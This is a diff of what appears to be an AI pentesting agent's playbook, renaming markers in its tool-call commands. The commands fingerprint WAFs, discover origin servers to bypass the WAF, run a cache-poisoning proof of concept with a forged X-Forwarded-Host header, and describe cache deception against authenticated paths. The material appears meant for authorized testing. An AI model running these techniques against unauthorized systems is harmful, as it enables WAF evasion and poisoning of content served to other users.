@@ -371,7 +371,7 @@ INC-010 lesson). With no artifact, report PREFLIGHT: FAIL and stop.
 
 STEP 1, identify the edge from the response itself:
 
-eclyra_execute_command(command="bash -c 'timeout 20 curl -sSI -A dm-edge {{TARGET}} 2>&1'")
+eclyra_execute_command(command="bash -c 'timeout 20 curl -sSI -A lyra-edge {{TARGET}} 2>&1'")
 eclyra_execute_command(command="bash -c 'timeout 60 wafw00f -a {{TARGET}} 2>&1'")
 eclyra_execute_command(command="bash -c 'timeout 60 httpx -u {{TARGET}} -title -tech-detect -status-code -cdn -server -json 2>/dev/null | jq .'")
 
@@ -419,7 +419,7 @@ PHASE 2: ORIGIN DISCOVERY (reaching it bypasses WAF, rate limits and geo rules)
   shares a subnet with the web origin:
   eclyra_execute_command(command="bash -c 'timeout 10 dig +short MX <domain>; timeout 10 dig +short TXT <domain> | grep -i spf'")
 - Direct-to-origin confirmation, pinning the Host:
-  eclyra_execute_command(command="bash -c 'timeout 20 curl -sk -o /tmp/dm_origin.html -w \"%{http_code} %{size_download}\\n\" --resolve <host>:443:<candidate-ip> https://<host>/'")
+  eclyra_execute_command(command="bash -c 'timeout 20 curl -sk -o /tmp/lyra_origin.html -w \"%{http_code} %{size_download}\\n\" --resolve <host>:443:<candidate-ip> https://<host>/'")
   CONFIRMED when the body matches the CDN-served body (same title, same length,
   same application cookie) AND no CF-Ray is present. A bare 200 from a default
   vhost is NOT proof: compare bodies, not status codes.
@@ -472,7 +472,7 @@ PHASE 4: WAF BYPASS AND CACHE ABUSE
 - Cache poisoning through unkeyed inputs (X-Forwarded-Host, X-Forwarded-Scheme,
   X-Original-URL, X-Rewrite-URL, X-Host, X-Forwarded-Port), always on a cache
   buster you own:
-  eclyra_execute_command(command="bash -c 'timeout 20 curl -s \"https://<host>/?dmcb=DM1\" -H \"X-Forwarded-Host: dm-poison.invalid\" -o /tmp/dm_a.html -D- | grep -iE \"^(x-cache|age|cf-cache)\"; sleep 1; timeout 20 curl -s \"https://<host>/?dmcb=DM1\" -o /tmp/dm_b.html -D- | grep -iE \"^(x-cache|age)\"; grep -c dm-poison.invalid /tmp/dm_b.html'")
+  eclyra_execute_command(command="bash -c 'timeout 20 curl -s \"https://<host>/?dmcb=DM1\" -H \"X-Forwarded-Host: lyra-poison.invalid\" -o /tmp/lyra_a.html -D- | grep -iE \"^(x-cache|age|cf-cache)\"; sleep 1; timeout 20 curl -s \"https://<host>/?dmcb=DM1\" -o /tmp/lyra_b.html -D- | grep -iE \"^(x-cache|age)\"; grep -c lyra-poison.invalid /tmp/lyra_b.html'")
   A marker served from cache to a request that never sent the header is CONFIRMED.
 - Cache deception: append a static-looking suffix to an authenticated path
   (/account/settings/x.css, /account;.js, /account%0a.css). If the edge caches the
